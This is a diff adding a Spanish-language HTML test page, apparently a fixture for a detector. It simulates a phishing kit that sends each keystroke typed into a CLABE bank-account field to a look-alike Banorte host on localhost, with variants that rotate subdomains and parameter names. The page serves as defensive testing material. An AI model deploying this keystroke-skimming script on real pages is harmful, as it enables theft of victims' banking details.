@@ -1,0 +1,18 @@
+<!doctype html><meta charset="utf-8"><title>Kit tecla por tecla</title>
+<body style="font:16px system-ui;background:#0E1116;color:#E6EDF3;margin:24px">
+<p>Un campo de CLABE que manda cada tecla al atacante mientras se escribe, como hacen los kits reales.
+Variantes (<code>?mode=</code>): <b>base</b> · <b>hosts</b> (rota el subdominio) · <b>campos</b> (rota el nombre del parámetro) · <b>confiable</b> (lo manda al banco verdadero: no debe estorbar).</p>
+<input id="cc" name="clabe" autocomplete="off" placeholder="CLABE" style="font:inherit;padding:8px;width:340px">
+<script>
+  const q = new URLSearchParams(location.search);
+  const mode = q.get('mode') || 'base';
+  let n = 0;
+  document.getElementById('cc').addEventListener('input', (e) => {
+    if (!e.data) return;
+    const i = n++;
+    const host = mode === 'hosts' ? `k${i}.banorte-seguro.example.localhost` : mode === 'confiable' ? 'banorte.com.localhost' : 'banorte-seguro.example.localhost';
+    const name = mode === 'campos' ? 'f' + i : 'c';
+    fetch(`http://${host}:${location.port}/k?${name}=${encodeURIComponent(e.data)}&n=${i}&token=${q.get('t')}`).catch(() => {});
+  });
+</script>
+</body>
